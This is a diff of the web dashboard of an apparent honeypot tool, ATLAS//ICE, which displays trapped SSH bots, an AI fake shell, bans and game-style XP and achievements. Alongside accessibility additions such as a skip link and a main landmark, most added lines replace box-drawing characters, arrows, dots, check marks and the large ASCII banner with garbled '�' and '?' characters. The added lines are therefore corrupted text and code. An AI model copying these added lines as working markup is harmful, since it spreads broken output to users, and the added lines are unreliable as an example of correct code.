@@ -30,9 +30,9 @@ h1,h2{font-weight:700;line-height:1.05;margin:0}
 body{counter-reset:sec}
 .box{position:relative}
 .box::before,.box::after{position:absolute;font:14px/1 "JetBrains Mono",monospace;color:var(--accent);opacity:.7;pointer-events:none}
-.box::before{content:"┌─";left:-1px;top:-1px}
-.box::after{content:"─┘";right:-1px;bottom:-1px}
-.box h2::before{counter-increment:sec;content:"■ //" counter(sec,decimal-leading-zero) " ";font:600 13px "JetBrains Mono",monospace;color:var(--dim);vertical-align:middle;margin-right:4px}
+.box::before{content:"��";left:-1px;top:-1px}
+.box::after{content:"��";right:-1px;bottom:-1px}
+.box h2::before{counter-increment:sec;content:"� //" counter(sec,decimal-leading-zero) " ";font:600 13px "JetBrains Mono",monospace;color:var(--dim);vertical-align:middle;margin-right:4px}
 .ascii{font:11px/1.15 "JetBrains Mono",monospace;white-space:pre;margin:0;color:var(--dim)}
 /* sections reveal once as they scroll in: the frame draws itself from the corners, the
    content rises, the bars fill */
@@ -74,8 +74,14 @@ body{counter-reset:sec}
 @media(prefers-reduced-motion:reduce){.canNew{animation:none}}
 @media(max-width:760px){.canCase{grid-template-columns:minmax(0,1fr)}.canGap{border:0;padding:4px 16px!important;justify-content:start;background:none}.canGap span{padding:0}}
 </style>
+
+<style>
+.skip-link{position:fixed;left:8px;top:8px;z-index:10000;transform:translateY(calc(-100% - 12px));padding:10px 14px;background:#07060b;color:#f6ff3a;border:2px solid #f6ff3a;font:700 14px/1.3 system-ui,sans-serif;text-decoration:none}
+.skip-link:focus{transform:none}
+</style>
 </head>
 <body>
+<a class="skip-link" href="#main-content">Skip to main content</a>
 
 <style>
 header{border-bottom:1px solid var(--line);background:linear-gradient(90deg,color-mix(in srgb,var(--red) 13%,#0000),#0000 40%)}
@@ -137,19 +143,19 @@ header .wrap{padding-bottom:0}
 </style>
 <header><div class="wrap">
   <div class="brand"><h1 class="logo glitch"><b>ATLAS</b><span>//ICE</span></h1>
-  <pre class="banner glitch" aria-hidden="true"><b> █████╗ ████████╗██╗      █████╗ ███████╗
-██╔══██╗╚══██╔══╝██║     ██╔══██╗██╔════╝
-███████║   ██║   ██║     ███████║███████╗
-██╔══██║   ██║   ██║     ██╔══██║╚════██║
-██║  ██║   ██║   ███████╗██║  ██║███████║
-╚═╝  ╚═╝   ╚═╝   ╚══════╝╚═╝  ╚═╝╚══════╝</b><span>    ██╗ ██╗██╗ ██████╗███████╗
-   ██╔╝██╔╝██║██╔════╝██╔════╝
-  ██╔╝██╔╝ ██║██║     █████╗  
- ██╔╝██╔╝  ██║██║     ██╔══╝  
-██╔╝██╔╝   ██║╚██████╗███████╗
-╚═╝ ╚═╝    ╚═╝ ╚═════╝╚══════╝</span></pre><span class="ver" id="ver" hidden title="ATLAS//ICE version running on this server"></span></div>
+  <pre class="banner glitch" aria-hidden="true"><b> ����ۻ �������ۻ�ۻ      ����ۻ ������ۻ
+������ۻ�������ͼ�ۺ     ������ۻ������ͼ
+������ۺ   �ۺ   �ۺ     ������ۺ������ۻ
+������ۺ   �ۺ   �ۺ     ������ۺ������ۺ
+�ۺ  �ۺ   �ۺ   ������ۻ�ۺ  �ۺ������ۺ
+�ͼ  �ͼ   �ͼ   ������ͼ�ͼ  �ͼ������ͼ</b><span>    �ۻ �ۻ�ۻ �����ۻ������ۻ
+   ��ɼ��ɼ�ۺ������ͼ������ͼ
+  ��ɼ��ɼ �ۺ�ۺ     ����ۻ  
+ ��ɼ��ɼ  �ۺ�ۺ     ����ͼ  
+��ɼ��ɼ   �ۺ������ۻ������ۻ
+�ͼ �ͼ    �ͼ �����ͼ������ͼ</span></pre><span class="ver" id="ver" hidden title="ATLAS//ICE version running on this server"></span></div>
   <div class="me">
-    <div class="status"><i class="dot" id="dot"></i><span id="stat">Connecting to node…</span></div>
+    <div class="status"><i class="dot" id="dot"></i><span id="stat">Connecting to node.</span></div>
     <div class="streak" id="streak" hidden><svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" aria-hidden="true"><path d="M12 2c1 4 6 6 6 12a6 6 0 0 1-12 0c0-3 2-5 3-7 1 2 2 3 3 3 0-3-1-5 0-8z"/></svg><span></span></div>
     <div class="chip" id="chip" hidden><div class="hex" id="chipLv">1</div><div><div style="font-size:14px;display:flex;justify-content:space-between;gap:12px"><span id="chipRank"></span><span class="mono" id="chipXp" style="color:var(--dim);font-size:13px"></span></div><div class="xpb"><i id="chipBar" style="width:0"></i></div></div></div>
     <button type="button" class="set" id="setBtn" hidden aria-haspopup="dialog">Settings</button>
@@ -195,7 +201,7 @@ header .wrap{padding-bottom:0}
 details.fold{margin-bottom:16px}details.sub-fold{margin:12px 0}details.sub-fold>summary{background:var(--tile)}details.sub-fold>.troph{margin-top:10px}
 details.fold>summary{cursor:pointer;list-style:none;color:var(--ink);background:var(--panel);border:1px solid var(--line-control);padding:var(--space-8) var(--space-16);min-height:var(--control-md);font:700 16px/24px "Chakra Petch",sans-serif}
 details.fold>summary::-webkit-details-marker{display:none}
-details.fold>summary::before{content:"▸ ";color:var(--accent)}details.fold[open]>summary::before{content:"▾ "}
+details.fold>summary::before{content:"? ";color:var(--accent)}details.fold[open]>summary::before{content:"? "}
 details.fold>summary em{font-style:normal;font-weight:500;color:var(--dim);font-size:13px;margin-left:6px}
 details.fold>.box,details.fold>.row{margin-top:10px}
 #helpBox p{margin:0 0 12px;max-width:75ch}#helpBox p:last-child{margin:0}.helpdl{display:grid;grid-template-columns:max-content 1fr;gap:6px 16px;margin:0 0 12px}.helpdl dt{color:var(--accent);font-weight:600}.helpdl dd{margin:0;color:var(--dim)}
@@ -245,21 +251,22 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 .k .sc i{font-style:normal}.k .sc .nx{color:var(--c,var(--accent))}
 .note{grid-column:1/-1;font-size:13px;color:var(--dim);margin:0}
 </style>
+<main id="main-content" tabindex="-1">
 <section class="wrap hero">
   <div class="hcol">
-  <div class="globe" id="globe"><div class="tag mono"><i></i>last attack: <strong id="last">—</strong></div>
+  <div class="globe" id="globe"><div class="tag mono"><i></i>last attack: <strong id="last">-</strong></div>
     <div class="gkey mono" id="gKey" hidden>attacks by country<i></i><span><b>1</b><b id="gMax"></b></span></div>
     <div id="gNames" aria-hidden="true"></div>
     <div id="gLock" aria-hidden="true" hidden><svg viewBox="0 0 22 22"><path d="M0 5V0h5M17 0h5v5M22 17v5h-5M5 22H0v-5"/><path class="ld" d="M24 -2l8 -8h10" opacity=".6"/></svg><p></p></div>
-    <div class="ginfo mono" id="gInfo" role="status" hidden><button type="button" id="gClose" aria-label="Close">✕</button><h3></h3><p></p></div>
+    <div class="ginfo mono" id="gInfo" role="status" hidden><button type="button" id="gClose" aria-label="Close">?</button><h3></h3><p></p></div>
     <div class="gbtn"><button type="button" class="sm" id="tlPlay" aria-pressed="false">Time-lapse</button><button type="button" class="sm" id="tlRec" aria-pressed="false">Record video</button></div>
     <div class="tlbar" id="tlBar" hidden><div><span id="tlSpan">replaying the last 7 days</span><b id="tlDate"></b></div><div class="pb"><i id="tlProg"></i></div><div style="text-align:right"><span>attacks</span><b id="tlCount">0</b></div></div></div>
     <div class="kstrip">
-      <div class="k" style="--c:var(--yellow)" title="Bots stuck right now in the fake SSH login that never finishes (the tarpit)"><p>Trapped now</p><div class="ring" data-for="kNow"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">◂</span><span class="aw r" aria-hidden="true">▸</span><div id="kNow">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
-      <div class="k" title="Total time bots have lost in the tarpit and in the fake shell"><p>Time wasted</p><div class="ring" data-for="kTime"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">◂</span><span class="aw r" aria-hidden="true">▸</span><div id="kTime">0 h</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
-      <div class="k" style="--c:var(--red)" title="Addresses the traps had blocked by the firewall"><p>IPs banned</p><div class="ring" data-for="kBan"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">◂</span><span class="aw r" aria-hidden="true">▸</span><div id="kBan">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
-      <div class="k" style="--c:var(--violet)" title="Visits to the fake Linux shell. The visitors think they broke in"><p>AI shell</p><div class="ring" data-for="kAi"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">◂</span><span class="aw r" aria-hidden="true">▸</span><div id="kAi">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
-      <div class="k" style="--c:var(--accent)" title="Addresses reported by other CrowdSec users, blocked here too"><p>Community</p><div class="ring" data-for="kComm"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">◂</span><span class="aw r" aria-hidden="true">▸</span><div id="kComm">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
+      <div class="k" style="--c:var(--yellow)" title="Bots stuck right now in the fake SSH login that never finishes (the tarpit)"><p>Trapped now</p><div class="ring" data-for="kNow"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">?</span><span class="aw r" aria-hidden="true">?</span><div id="kNow">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
+      <div class="k" title="Total time bots have lost in the tarpit and in the fake shell"><p>Time wasted</p><div class="ring" data-for="kTime"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">?</span><span class="aw r" aria-hidden="true">?</span><div id="kTime">0 h</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
+      <div class="k" style="--c:var(--red)" title="Addresses the traps had blocked by the firewall"><p>IPs banned</p><div class="ring" data-for="kBan"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">?</span><span class="aw r" aria-hidden="true">?</span><div id="kBan">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
+      <div class="k" style="--c:var(--violet)" title="Visits to the fake Linux shell. The visitors think they broke in"><p>AI shell</p><div class="ring" data-for="kAi"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">?</span><span class="aw r" aria-hidden="true">?</span><div id="kAi">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
+      <div class="k" style="--c:var(--accent)" title="Addresses reported by other CrowdSec users, blocked here too"><p>Community</p><div class="ring" data-for="kComm"><svg viewBox="0 0 100 100" aria-hidden="true"></svg><span class="aw l" aria-hidden="true">?</span><span class="aw r" aria-hidden="true">?</span><div id="kComm">0</div></div><div class="sc" aria-hidden="true"><i>0</i><i class="nx"></i></div></div>
     </div>
     <p class="note" id="note"></p>
   </div>
@@ -290,7 +297,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 <section class="wrap row" id="nowRow">
 
   <div class="box">
-    <div class="sub"><h2>Event <em>feed</em> <a href="#log" class="flink" id="logLink" hidden>Full log <i aria-hidden="true">→</i></a></h2><span class="small">What attackers are doing in the traps, newest first.</span></div>
+    <div class="sub"><h2>Event <em>feed</em> <a href="#log" class="flink" id="logLink" hidden>Full log <i aria-hidden="true"></i></a></h2><span class="small">What attackers are doing in the traps, newest first.</span></div>
     <div class="feed mono" id="feed"></div>
   </div>
 
@@ -354,7 +361,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
     <div class="spg short" id="speciesGrid"></div><button type="button" class="showall"></button>
     <details class="fold sub-fold" data-fold="trophies"><summary>Trophy case <em>the best specimen of each species, kept for good</em></summary>
     <div class="troph" id="trophies"></div></details>
-    <div class="cardh"><p class="kind">Latest cards</p><button type="button" id="cardsL" aria-label="Previous cards">◀</button><button type="button" id="cardsR" aria-label="More cards">▶</button></div>
+    <div class="cardh"><p class="kind">Latest cards</p><button type="button" id="cardsL" aria-label="Previous cards">?</button><button type="button" id="cardsR" aria-label="More cards">?</button></div>
     <div class="cards" id="cards"></div>
   </div>
 </section>
@@ -376,7 +383,7 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 </section>
 <section class="wrap row" id="progress" hidden>
   <div class="box lvl">
-    <div class="top"><div class="hex" id="lvNum">1</div><div><div class="small">Current level</div><h3 id="lvRank">—</h3><div class="small" id="lvNext"></div></div></div>
+    <div class="top"><div class="hex" id="lvNum">1</div><div><div class="small">Current level</div><h3 id="lvRank">-</h3><div class="small" id="lvNext"></div></div></div>
     <div class="xpb"><i id="lvBar" style="width:0"></i></div>
     <div class="next" id="lvUnlock"></div>
     <div class="small" style="margin-bottom:8px">Today: <b style="color:var(--ink)" id="todayXp">+0 XP</b></div>
@@ -424,12 +431,13 @@ details.fold>.box,details.fold>.row{margin-top:10px}
 <section class="wrap">
   <details id="demoBox" hidden>
     <summary>Load your own events (JSON)</summary>
-    <p class="mono" style="font-size:13px;color:var(--dim)">An array of events, e.g. [{"ip":"203.0.113.7","country":"CN","stage":1,"msg":"tarpit SSH"}] · stage 1 tarpit, 2 AI shell, 3 ban</p>
+    <p class="mono" style="font-size:13px;color:var(--dim)">An array of events, e.g. [{"ip":"203.0.113.7","country":"CN","stage":1,"msg":"tarpit SSH"}] � stage 1 tarpit, 2 AI shell, 3 ban</p>
     <textarea id="json" aria-label="Events JSON"></textarea>
     <button id="load" class="pri" style="margin-top:8px">Inject into feed</button>
     <p id="err" class="mono" style="color:var(--red);font-size:13px"></p>
   </details>
 </section>
+</main>
 
 <style>
 .lvl .top{display:flex;align-items:center;gap:var(--space-16);margin-bottom:14px}
@@ -708,8 +716,8 @@ div.boss span{font-size:13px;color:var(--dim)}
 .endline{max-width:1240px;margin:8px auto 24px;padding:0 16px;color:var(--dim);font:12px/1.2 "JetBrains Mono",monospace;white-space:pre;overflow:hidden}
 .endline span{color:var(--dim)}
 </style>
-<pre class="endline" aria-hidden="true">░▒▓████████████████████████████████████████████████████████████████████████████████████████████████▓▒░
-<span>  // ICE WALL HOLDING · ALL TRAPS ARMED · CONNECTION TERMINATED_</span></pre>
+<pre class="endline" aria-hidden="true">��������������������������������������������������������������������������������������������������۲��
+<span>  // ICE WALL HOLDING � ALL TRAPS ARMED � CONNECTION TERMINATED_</span></pre>
 <p class="credit" id="credit" hidden>Live from a real server. Every attack shown here hit a trap: nothing real was touched. Built with <a href="https://github.com/canardu1/atlas-ice">ATLAS//ICE</a>.</p>
 
 <style>
@@ -936,7 +944,7 @@ option{background:var(--tile);color:var(--ink)}
     <label for="s_NETCRAFT_EMAIL">Email for Netcraft</label><input type="email" id="s_NETCRAFT_EMAIL" data-k="NETCRAFT_EMAIL" placeholder="empty = no reports to Netcraft" spellcheck="false" autocomplete="off"></div>
   </fieldset>
   <fieldset><legend>Galah: AI answers for unknown web pages</legend>
-    <p class="help" style="margin-top:0">When a bot asks the fake web server for a page it does not have, the AI provider above writes a believable one instead of “not found”. Each new path costs one AI call; a path already answered comes from Galah's cache for 30 days, free. Needs a provider other than <i>none</i>.</p>
+    <p class="help" style="margin-top:0">When a bot asks the fake web server for a page it does not have, the AI provider above writes a believable one instead of "not found". Each new path costs one AI call; a path already answered comes from Galah's cache for 30 days, free. Needs a provider other than <i>none</i>.</p>
     <div class="row2"><label for="s_GALAH">Answer unknown paths with Galah</label><input type="checkbox" id="s_GALAH" data-k="GALAH">
     <label for="s_GALAH_DAILY">At most this many new paths a day</label><input type="number" min="1" max="5000" id="s_GALAH_DAILY" data-k="GALAH_DAILY">
     <label for="s_GALAH_IP_DAILY">At most this many per attacker a day</label><input type="number" min="1" max="500" id="s_GALAH_IP_DAILY" data-k="GALAH_IP_DAILY"></div>
@@ -1270,8 +1278,8 @@ const ringSet=(id,v,fmt)=>{
   const r=document.querySelector(`.ring[data-for="${id}"]`);if(!r)return;
   const nx=nextMile(Math.max(0,v)),on=Math.round(RT*Math.max(0,v)/nx);
   r.querySelectorAll('line:not(.cross)').forEach((l,i)=>l.classList.toggle('on',i<on));
-  const sc=r.nextElementSibling;if(sc)sc.querySelector('.nx').textContent='→ '+fmt(nx);
-  r.closest('.k').title=r.closest('.k').title.replace(/ ·.*$/,'')+` · next milestone ${fmt(nx)}`};
+  const sc=r.nextElementSibling;if(sc)sc.querySelector('.nx').textContent=' '+fmt(nx);
+  r.closest('.k').title=r.closest('.k').title.replace(/ �.*$/,'')+` � next milestone ${fmt(nx)}`};
 const countTo=(el,v,fmt,calm)=>{
   if(!el)return;v=+v||0;
   if(!v&&calm){cancelAnimationFrame(el._raf);el.classList.add('calm');el.textContent=calm;el._v=0;return}
@@ -1385,8 +1393,8 @@ const line=e=>{
   const [lab,cls]=evLabel(e);
   const d=document.createElement('div');
   const t=e.t?new Date(e.t):new Date();
-  if(!PUBLIC&&e.ip)d.dataset.ip=e.ip;
-  d.innerHTML=`<span class="t">${t.toLocaleTimeString('en-GB')}</span> <span class="${cls}">[${lab}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} · ${esc(e.msg)}`;
+  if(!PUBLIC&&e.ip){d.dataset.ip=e.ip;d.setAttribute('role','button');d.tabIndex=0}
+  d.innerHTML=`<span class="t">${t.toLocaleTimeString('en-GB')}</span> <span class="${cls}">[${lab}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} � ${esc(e.msg)}`;
   feed.querySelector('.empty')?.remove();feed.prepend(d);while(feed.children.length>40)feed.lastChild.remove();
 };
 // the globe is never dead: with nothing new for a while it replays, faintly, an arc
@@ -1402,7 +1410,7 @@ setInterval(()=>{
 const onEvent=(e,count)=>{
   line(e);
   if(!e.kind){ // a report or an unban is our own move: it does not fly over the globe
-    $('last').textContent=e.country||'—';
+    $('last').textContent=e.country||'-';
     attack(e);if(e.lat!=null&&e.lon!=null)remember(e.lat,e.lon,e.stage);
   }
   fx(e.stage);
@@ -1427,7 +1435,7 @@ const toEnd=()=>{if(term._follow)term.scrollTop=term.scrollHeight};
 const wait=ms=>new Promise(r=>setTimeout(r,ms));
 const play=async()=>{
   const my=++gen;
-  if(!replay.length){term.textContent='';term.append(span('p','root@backup-office:~# '),span('cur','█'));return}
+  if(!replay.length){term.textContent='';term.append(span('p','root@backup-office:~# '),span('cur','�'));return}
   if(STILL){ // reduced motion: the last session appears already written
     term.textContent='';replay.forEach((c,i)=>{term.append(span('p',promptOf(c.host)),span('c',c.cmd+'\n'),outNode('r:'+i,c.out,c.trunc),iceNode(c))});
     term.scrollTop=term.scrollHeight;return}
@@ -1474,13 +1482,13 @@ const outParts=out=>{
 // ICE's comment on a command, written by the brain (quips.go)
 const iceText=c=>c.ice?'  ICE> '+c.ice+'\n':'';
 const iceNode=c=>c.ice?span('ice',iceText(c)):'';
-const ocutMark=()=>{const c=document.createElement('span');c.className='ocut';c.textContent='[output cut — rest not kept]\n';return c};
+const ocutMark=()=>{const c=document.createElement('span');c.className='ocut';c.textContent='[output cut - rest not kept]\n';return c};
 const outFill=(w,rest,trunc)=>{w.textContent=rest;if(trunc)w.append(ocutMark())};
 const outRest=(w,key,rest,trunc,nl)=>{
   const r=document.createElement('span');r.className='oRest';r.hidden=true;r.textContent=rest;
   if(trunc)r.append(ocutMark());
   const m=document.createElement('button');m.type='button';m.className='more';m.dataset.k=key;
-  m.textContent=nl>0?`+ ${nl} lines — show all`:'+ more — show all';
+  m.textContent=nl>0?`+ ${nl} lines - show all`:'+ more - show all';
   w.append(r,m,'\n');
 };
 const outNode=(key,out,trunc)=>{
@@ -1497,18 +1505,19 @@ const abuseLink=ip=>PUBLIC?'':`<a class="abuselink noprint" href="https://www.ab
 const ipBtn=ip=>{if(PUBLIC)return span('ip',ip);const e=document.createElement('button');e.type='button';e.dataset.ip=ip;e.textContent=ip;e.title='Open the dossier';return e};
 const LABEL={data:'Customer data',aikeys:'AI API keys',dbcreds:'Database credentials',syspass:'System passwords and SSH keys',persist:'Persistence',payload:'Download and run',miner:'Crypto mining',botnet:'Botnet',tracks:'Covering tracks',recon:'Reconnaissance',hpcheck:'Checking for a honeypot'};
 const goals=ids=>(ids||[]).length?[span('goal','after: '+ids.slice(0,3).map(i=>LABEL[i]||i).join(', '))]:[];
-const headLine=(el,parts)=>{el.textContent='';parts.forEach((p,i)=>{if(i)el.append(' · ');el.append(p)})};
+const headLine=(el,parts)=>{el.textContent='';parts.forEach((p,i)=>{if(i)el.append(' � ');el.append(p)})};
 const drawHead=()=>{
   const h=$('termHead'),cur=LIVES.find(x=>x.id===SEL);
   if(cur){
     const n=cur.cmds.length;
     const hm=cur.human?[span('ban','HUMAN'+(cur.humanWhy&&cur.humanWhy.length?': '+cur.humanWhy.join('; '):''))]:[];
-    const bn=cur.ban&&cur.ban.active?[span('ban','banned'+(cur.ban.left?` · ${cur.ban.left} left`:''))]:[];
-    headLine(h,[span('',cur.oneOff?'One-off commands':(cur.idle?'Inside · inactive':'Inside now')),ipBtn(cur.ip),cur.country||'Unknown',...(cur.client?[cur.client]:[]),span('clk',clock(Math.max(0,(Date.now()-Date.parse(cur.start))/1000))),`${cur.total&&cur.total!==n?`${n} of ${cur.total}`:n} command${(cur.total||n)===1?'':'s'}`,...hm,...bn,...goals(cur.intents)]);
+    const bn=cur.ban&&cur.ban.active?[span('ban','banned'+(cur.ban.left?` � ${cur.ban.left} left`:''))]:[];
+    const time=span('clk',clock(Math.max(0,(Date.now()-Date.parse(cur.start))/1000)));time.setAttribute('aria-hidden','true');
+    headLine(h,[span('',cur.oneOff?'One-off commands':(cur.idle?'Inside � inactive':'Inside now')),ipBtn(cur.ip),cur.country||'Unknown',...(cur.client?[cur.client]:[]),time,`${cur.total&&cur.total!==n?`${n} of ${cur.total}`:n} command${(cur.total||n)===1?'':'s'}`,...hm,...bn,...goals(cur.intents)]);
   }else if(REPINFO){
     const r=REPINFO;
     if(r.boss)headLine(h,[span('','Boss fight replay'),ipBtn(r.ip),r.country||'Unknown']);
-    else headLine(h,[span('',r.oneOff?'Last visitor · one-off commands':'Last visitor'),ipBtn(r.ip),r.country||'Unknown',span('',ago(r.end)),`${r.cmds} command${r.cmds===1?'':'s'}`,...(r.banned?[span('ban','banned ✓')]:[]),...goals(r.intents)]);
+    else headLine(h,[span('',r.oneOff?'Last visitor � one-off commands':'Last visitor'),ipBtn(r.ip),r.country||'Unknown',span('',ago(r.end)),`${r.cmds} command${r.cmds===1?'':'s'}`,...(r.banned?[span('ban','banned V')]:[]),...goals(r.intents)]);
   }else h.textContent=LIVE?'Nobody has tried the fake shell yet.':'Demo session';
 };
 const drawLive=()=>{
@@ -1519,19 +1528,19 @@ const drawLive=()=>{
   gen++; // stop the replay loop
   if(!LIVES.some(x=>x.id===SEL))SEL=LIVES[LIVES.length-1].id;
   const act=LIVES.filter(x=>!x.idle).length;
-  badge.hidden=false;badge.textContent=`● LIVE · ${act} inside${LIVES.length-act?` · ${LIVES.length-act} inactive`:''}`;
+  badge.hidden=false;badge.textContent=`? LIVE � ${act} inside${LIVES.length-act?` � ${LIVES.length-act} inactive`:''}`;
   tabs.textContent='';
   for(const x of LIVES){
     const b=document.createElement('button');b.type='button';b.setAttribute('role','tab');b.dataset.live=x.id;
     b.setAttribute('aria-selected',x.id===SEL?'true':'false');
-    b.textContent=`${x.ip} · ${x.cc||'??'} · ${x.total||x.cmds.length}${x.oneOff?' one-off':''}${x.idle?' inactive':''}${x.human?' · HUMAN':''}${x.ban&&x.ban.active?' banned':''}`;tabs.append(b);
+    b.textContent=`${x.ip} � ${x.cc||'??'} � ${x.total||x.cmds.length}${x.oneOff?' one-off':''}${x.idle?' inactive':''}${x.human?' � HUMAN':''}${x.ban&&x.ban.active?' banned':''}`;tabs.append(b);
   }
   drawHead();
   const cur=LIVES.find(x=>x.id===SEL);term.textContent='';
   const PR=h=>cur.proto==='telnet'?'router# ':promptOf(h);
   if(cur.total&&cur.total>cur.cmds.length)term.append(span('ocut',`(${cur.total-cur.cmds.length} earlier commands not kept)\n`));
   cur.cmds.forEach((c,i)=>{term.append(span('p',PR(c.host)),span('c',c.cmd+'\n'),outNode(SEL+':'+i,c.out,c.trunc),iceNode(c))});
-  if(!cur.oneOff)term.append(span('p',PR(cur.at)),span('cur','█'));
+  if(!cur.oneOff)term.append(span('p',PR(cur.at)),span('cur','�'));
   toEnd();
 };
 // someone new in the fake shell: the panel flashes once and the tab title says LIVE.
@@ -1543,7 +1552,7 @@ const onLive=list=>{
   for(const x of LIVES)SEEN_LIVE.add(x.ip);
   if(!LIVES.length)document.title=BASE_TITLE;
   else if(LIVE_READY&&fresh.length&&Date.now()-LAST_FLASH>60000){
-    LAST_FLASH=Date.now();document.title='● LIVE · '+BASE_TITLE;
+    LAST_FLASH=Date.now();document.title='? LIVE � '+BASE_TITLE;
     if(!STILL){const p=$('panel');p.classList.remove('flash');void p.offsetWidth;p.classList.add('flash');setTimeout(()=>p.classList.remove('flash'),1300)}
   }
   LIVE_READY=true;drawLive();
@@ -1663,7 +1672,7 @@ const drawGame=()=>{
   $('chipBar').style.width=$('lvBar').style.width=pct+'%';
   $('streak').hidden=!G.streak;$('streak').lastChild.textContent=`${G.streak}-day streak`;
   const nr=G.ranks.find(r=>r.lv>G.level);
-  $('lvNext').textContent=`${it(G.levelNext-G.xp)} XP to level ${G.level+1}`+(nr?` · ${nr.name} at level ${nr.lv}`:'');
+  $('lvNext').textContent=`${it(G.levelNext-G.xp)} XP to level ${G.level+1}`+(nr?` � ${nr.name} at level ${nr.lv}`:'');
   const nu=G.unlocks.filter(u=>u.lv>G.level).sort((a,b)=>a.lv-b.lv);
   const nl=nu.length?nu[0].lv:0,nn=nu.filter(u=>u.lv===nl).map(u=>`<b>${esc(u.name)}</b> ${esc({theme:'theme',globe:'globe skin',sound:'sound',effect:'effect'}[u.kind])}`);
   $('lvUnlock').innerHTML=nn.length?`Level ${nl} unlocks: ${nn.join(' and ')}`:'Everything unlocked. Respect.';
@@ -1677,12 +1686,12 @@ const drawGame=()=>{
   $('holder').innerHTML=H?`Most patient visitor: <b style="color:var(--ink)">${hrs(H.secs)}</b> in the ${esc((TRAPS[H.trap]||[H.trap])[0])}`:'';
   const left=Math.max(0,Date.parse(G.weekEnds)-Date.now()),dd=Math.floor(left/864e5),hh=Math.floor(left%864e5/36e5);
   $('weekLeft').textContent=`Reset in ${dd} days ${hh} hours`;
-  $('challenges').innerHTML=G.challenges.map(c=>`<div class="ch"><div class="h"><span>${c.done?'✓ ':''}${esc(c.name)}</span><span>+${it(c.reward)} XP</span></div><div class="b">${miniRing(c.progress/c.target,c.done?'var(--green)':'var(--accent)',`${Math.round(Math.min(1,c.progress/c.target)*100)} percent done`)}<span class="aw" aria-hidden="true">▸</span><span>${it(c.progress)}/${it(c.target)}${c.unit?' '+c.unit:''}</span></div></div>`).join('');
+  $('challenges').innerHTML=G.challenges.map(c=>`<div class="ch"><div class="h"><span>${c.done?'V ':''}${esc(c.name)}</span><span>+${it(c.reward)} XP</span></div><div class="b">${miniRing(c.progress/c.target,c.done?'var(--green)':'var(--accent)',`${Math.round(Math.min(1,c.progress/c.target)*100)} percent done`)}<span class="aw" aria-hidden="true">?</span><span>${it(c.progress)}/${it(c.target)}${c.unit?' '+c.unit:''}</span></div></div>`).join('');
   const A=G.achievements;
   $('achCount').textContent=`${A.filter(a=>a.unlocked).length} of ${A.length}`;
   $('ach').innerHTML=A.map(a=>a.secret&&!a.unlocked?`<div class="a sec"><div class="ic">${svg(IC.lock)}</div><div style="flex:1;min-width:0"><b>???</b><div class="d">A secret achievement</div></div></div>`:`<div class="a${a.unlocked?' on':''}"><div class="ic">${svg(IC[a.id]||IC.first_blood)}</div><div style="flex:1;min-width:0"><b>${esc(a.name)}</b><div class="d">${esc(a.desc)}</div>${a.unlocked?'':`<div class="pb"><div class="bar" style="--c:var(--dim)"><i style="width:${a.progress/a.target*100}%"></i></div><span>${it(a.progress)}/${it(a.target)}</span></div>`}</div></div>`).join('');
   $('ranks').innerHTML=G.ranks.map((r,i)=>{const n=G.ranks[i+1],cur=G.level>=r.lv&&(!n||G.level<n.lv),past=n&&G.level>=n.lv;
-    return `<div class="rk${cur?' cur':past?' past':''}">${cur&&G.levelNext>G.levelStart?miniRing((G.xp-G.levelStart)/(G.levelNext-G.levelStart),'var(--accent)',`level ${G.level}, progress to the next level`):`<span class="mono">Lv ${r.lv}</span>`}<b>${cur?`<small class="mono">LV ${r.lv} ▸ </small>`:''}${esc(r.name)}</b><span>${cur?'current':past?'passed':i===G.ranks.length-1?'final rank':`in ${r.lv-G.level} levels`}</span></div>`}).join('');
+    return `<div class="rk${cur?' cur':past?' past':''}">${cur&&G.levelNext>G.levelStart?miniRing((G.xp-G.levelStart)/(G.levelNext-G.levelStart),'var(--accent)',`level ${G.level}, progress to the next level`):`<span class="mono">Lv ${r.lv}</span>`}<b>${cur?`<small class="mono">LV ${r.lv} ? </small>`:''}${esc(r.name)}</b><span>${cur?'current':past?'passed':i===G.ranks.length-1?'final rank':`in ${r.lv-G.level} levels`}</span></div>`}).join('');
   const btn=(u,pressed,sw)=>`<button class="u" type="button" data-u="${u.id}" aria-pressed="${pressed}" ${owned(u)?'':'disabled'}>${sw}<span>${esc(u.name)}<small>${owned(u)?(pressed?'In use':'Unlocked'):`Unlocks at level ${u.lv}`}</small></span></button>`;
   $('uTheme').innerHTML=G.unlocks.filter(u=>u.kind==='theme').map(u=>btn(u,P.theme===u.id,`<i style="background:${u.color};box-shadow:0 0 10px ${u.color}"></i>`)).join('');
   $('uGlobe').innerHTML=G.unlocks.filter(u=>u.kind==='globe').map(u=>btn(u,P.globe===u.id,svg(IC.globetrotter))).join('');
@@ -1703,7 +1712,7 @@ const nextToast=()=>{
